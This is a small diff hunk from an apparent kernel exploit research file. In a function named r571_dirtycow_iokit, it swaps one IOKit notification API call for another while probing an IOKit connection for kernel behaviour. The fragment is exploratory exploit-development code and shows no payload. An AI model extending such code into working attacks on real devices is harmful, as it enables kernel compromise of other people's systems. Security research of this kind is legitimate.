@@ -38334,12 +38334,12 @@ void r571_dirtycow_iokit(void) {
             }
         }
 
-        /* Try selector 17: s_set_notify_port — might give us a notification port */
+        /* Try IOConnectSetNotificationPort — might give us a notification port */
         {
             mach_port_t notify_port;
             mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &notify_port);
-            kr = IOConnectSetNotificationType(conn, 0, notify_port, 0);
-            rlog("IOConnectSetNotificationType: kr=0x%08x\n", kr);
+            kr = IOConnectSetNotificationPort(conn, 0, notify_port, 0);
+            rlog("IOConnectSetNotificationPort: kr=0x%08x\n", kr);
             if (kr == KERN_SUCCESS) {
                 rlog("  Notification port set! Triggering activity...\n");
                 /* Do something that might trigger a notification */
